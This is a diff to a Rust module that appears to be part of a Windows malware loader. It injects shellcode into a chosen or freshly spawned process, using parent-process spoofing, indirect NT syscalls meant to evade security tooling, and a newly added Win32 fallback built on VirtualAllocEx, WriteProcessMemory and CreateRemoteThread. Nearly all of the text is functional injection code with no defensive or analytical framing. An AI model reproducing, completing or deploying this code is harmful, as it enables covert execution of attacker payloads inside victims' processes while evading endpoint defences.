@@ -2,16 +2,11 @@
 // Shellcode injection dispatcher using indirect NT syscalls.
 //
 // Consumes a TargetResult from target_select:
-//
 //   Existing(pid)  — opens the running process and injects directly.
 //   ToSpawn(path)  — spawns with PPID spoof, waits, then injects.
 //
-// Both paths share the same NT syscall injection tail:
-//   NtAllocateVirtualMemory (RW) → NtWriteVirtualMemory →
-//   NtProtectVirtualMemory (RX) → NtCreateThreadEx
-//
-// Execution jumps to the `syscall` instruction inside ntdll, so the kernel
-// return address points into ntdll rather than our allocation.
+// Process creation (CreateProcessW) is NOT gated on syscall resolution.
+// Injection uses NT syscalls when available, falls back to Win32 otherwise.
 
 use std::ffi::c_void;
 use std::ptr::null_mut;
@@ -41,11 +36,6 @@ const MEM_COMMIT_RESERVE:  u32   = 0x3000;
 const THREAD_ALL_ACCESS:   u32   = 0x001FFFFF;
 
 pub fn inject(parent_pid: u32, shellcode: &[u8]) -> Result<(), String> {
-    unsafe {
-        if !init_syscalls() {
-            return Err("syscall init failed".into());
-        }
-    }
     let target = find_inject_target().ok_or("no injectable target found")?;
     match target {
         TargetResult::Existing(pid) => inject_existing(pid, shellcode),
@@ -53,12 +43,11 @@ pub fn inject(parent_pid: u32, shellcode: &[u8]) -> Result<(), String> {
     }
 }
 
-// ── Shared NT syscall injection tail ─────────────────────────────────────────
+// ── NT syscall injection (preferred) ─────────────────────────────────────────
 
-unsafe fn do_inject(proc: *mut c_void, shellcode: &[u8]) -> Result<(), String> {
+unsafe fn inject_nt(proc: *mut c_void, shellcode: &[u8]) -> Result<(), String> {
     let fn_close = dynload::close_handle().ok_or("CloseHandle")?;
 
-    // NtAllocateVirtualMemory RW
     let mut base: *mut c_void = null_mut();
     let mut region_size = shellcode.len();
     let status = nt_alloc_virtual_memory(
@@ -69,23 +58,19 @@ unsafe fn do_inject(proc: *mut c_void, shellcode: &[u8]) -> Result<(), String> {
         return Err(format!("NtAllocateVirtualMemory: {:#x}", status as u32));
     }
 
-    // NtWriteVirtualMemory
     let status = nt_write_virtual_memory(
         proc, base,
-        shellcode.as_ptr() as *const c_void,
-        shellcode.len(), null_mut(),
+        shellcode.as_ptr() as *const c_void, shellcode.len(), null_mut(),
     );
     if status < 0 {
         return Err(format!("NtWriteVirtualMemory: {:#x}", status as u32));
     }
 
-    // NtProtectVirtualMemory RW → RX
     let mut protect_base = base;
     let mut protect_size = shellcode.len();
     let mut old: u32 = 0;
     nt_protect_virtual_memory(proc, &mut protect_base, &mut protect_size, PAGE_EXECUTE_READ, &mut old);
 
-    // NtCreateThreadEx
     let mut h_thread: *mut c_void = null_mut();
     let status = nt_create_thread_ex(
         &mut h_thread, THREAD_ALL_ACCESS, null_mut(),
@@ -99,6 +84,41 @@ unsafe fn do_inject(proc: *mut c_void, shellcode: &[u8]) -> Result<(), String> {
     Ok(())
 }
 
+// ── Win32 fallback injection ──────────────────────────────────────────────────
+
+unsafe fn inject_win32(proc: *mut c_void, shellcode: &[u8]) -> Result<(), String> {
+    let fn_valloc_ex   = dynload::virtual_alloc_ex()    .ok_or("VirtualAllocEx")?;
+    let fn_vprotect_ex = dynload::virtual_protect_ex()  .ok_or("VirtualProtectEx")?;
+    let fn_write_mem   = dynload::write_process_memory().ok_or("WriteProcessMemory")?;
+    let fn_crt         = dynload::create_remote_thread().ok_or("CreateRemoteThread")?;
+    let fn_close       = dynload::close_handle()        .ok_or("CloseHandle")?;
+
+    let mem = fn_valloc_ex(proc, null_mut(), shellcode.len(), MEM_COMMIT_RESERVE, PAGE_READWRITE);
+    if mem.is_null() { return Err("VirtualAllocEx failed".into()); }
+
+    if fn_write_mem(proc, mem, shellcode.as_ptr() as *const c_void, shellcode.len(), null_mut()) == 0 {
+        return Err("WriteProcessMemory failed".into());
+    }
+
+    let mut old: u32 = 0;
+    fn_vprotect_ex(proc, mem, shellcode.len(), PAGE_EXECUTE_READ, &mut old);
+
+    let h_thread = fn_crt(proc, null_mut(), 0, Some(std::mem::transmute(mem)), null_mut(), 0, null_mut());
+    if !h_thread.is_null() { let _ = fn_close(h_thread); }
+
+    Ok(())
+}
+
+// ── Shared dispatch ───────────────────────────────────────────────────────────
+
+unsafe fn do_inject(proc: *mut c_void, shellcode: &[u8]) -> Result<(), String> {
+    if init_syscalls() {
+        inject_nt(proc, shellcode)
+    } else {
+        inject_win32(proc, shellcode)
+    }
+}
+
 // ── Path A: inject into an already-running process ────────────────────────────
 
 fn inject_existing(pid: u32, shellcode: &[u8]) -> Result<(), String> {
@@ -107,9 +127,7 @@ fn inject_existing(pid: u32, shellcode: &[u8]) -> Result<(), String> {
         let fn_close = dynload::close_handle().ok_or("CloseHandle")?;
 
         let handle = fn_open(INJECT_ACCESS, 0, pid);
-        if handle.is_null() {
-            return Err("OpenProcess failed for existing target".into());
-        }
+        if handle.is_null() { return Err("OpenProcess failed".into()); }
 
         let result = do_inject(handle, shellcode);
         let _ = fn_close(handle);
@@ -130,9 +148,7 @@ fn inject_spawned(parent_pid: u32, target_path: &str, shellcode: &[u8]) -> Resul
         let fn_sleep          = dynload::sleep()                  .ok_or("Sleep")?;
 
         let parent_handle = fn_open_process(PROCESS_ALL_ACCESS, 0, parent_pid);
-        if parent_handle.is_null() {
-            return Err("OpenProcess (parent) failed".into());
-        }
+        if parent_handle.is_null() { return Err("OpenProcess (parent) failed".into()); }
 
         let mut attr_size: usize = 0;
         fn_init_attr(null_mut(), 1, 0, &mut attr_size);
